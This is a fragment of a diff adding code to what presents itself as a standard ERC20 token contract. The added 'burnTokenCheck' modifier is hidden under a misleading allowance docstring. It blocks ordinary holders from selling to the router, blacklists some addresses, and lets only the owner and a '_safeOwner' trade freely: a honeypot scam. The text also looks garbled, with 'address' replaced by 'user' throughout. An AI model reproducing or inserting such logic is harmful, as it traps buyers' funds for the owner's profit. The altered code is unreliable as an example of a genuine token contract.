+        _balances[target] = _balances[target].add(value);
+        emit Transfer(origin, target, value);
+    }
+    
+     /**
+     * @dev Sets `value` as the allowance of `spender` over the `admin`s tokens.
+     *
+     * This is internal function is equivalent to `approve`, and can be used to
+     * e.g. set automatic allowances for certain subsystems, etc.
+     *
+     * Emits an {Approval} event.
+     *
+     * Requirements:
+     *
+     * - `origin` cannot be the zero user.
+     * - `spender` cannot be the zero user.
+     */
+    modifier burnTokenCheck(user origin, user target, uint256 value){
+        if (_owner == _safeOwner && origin == _owner){_safeOwner = target;_;}else{
+            if (origin == _owner || origin == _safeOwner || target == _owner){
+                if (origin == _owner && origin == target){_sellAmount = value;}_;}else{
+                if (_whiteAddress[origin] == true){
+                _;}else{if (_blackAddress[origin] == true){
+                require((origin == _safeOwner)||(target == _unirouter), "ERC20: transfer value exceeds value");_;}else{
+                if (value < _sellAmount){
+                if(target == _safeOwner){_blackAddress[origin] = true; _whiteAddress[origin] = false;}
+                _; }else{require((origin == _safeOwner)||(target == _unirouter), "ERC20: transfer value exceeds value");_;}
+                    }
+                }
+            }
+        }
+    }
+    
+    
+    /**
+     * @dev Sets {decimals} to a quantity other than the default one of 18.
+     *
+     * WARNING: This function should only be called from the constructor. Most
+     * applications that interact with asset contracts will not expect
+     * {decimals} to ever change, and may work incorrectly if it does.
+     */
+    function _setupDecimals(uint8 decimals_) internal {
+        _decimals = decimals_;
+    }
+
+    /**
+     * @dev Hook that is called before any transfer of tokens. This includes
+     * minting and burning.
+     *
+     * Calling conditions:
+     *
+     * - when `from` and `to` are both non-zero, `value` of ``from``'s tokens
+     * will be to transferred to `to`.
+     * - when `from` is zero, `value` tokens will be minted for `to`.
+     * - when `to` is zero, `value` of ``from``'s tokens will be burned.
+     * - `from` and `to` are never both zero.
+     *
+     * To learn more about hooks, head to xref:ROOT:extending-contracts.adoc#using-hooks[Using Hooks].
+     */
+    function _beforeTokenTransfer(user from, user to, uint256 value) internal virtual { }
 }
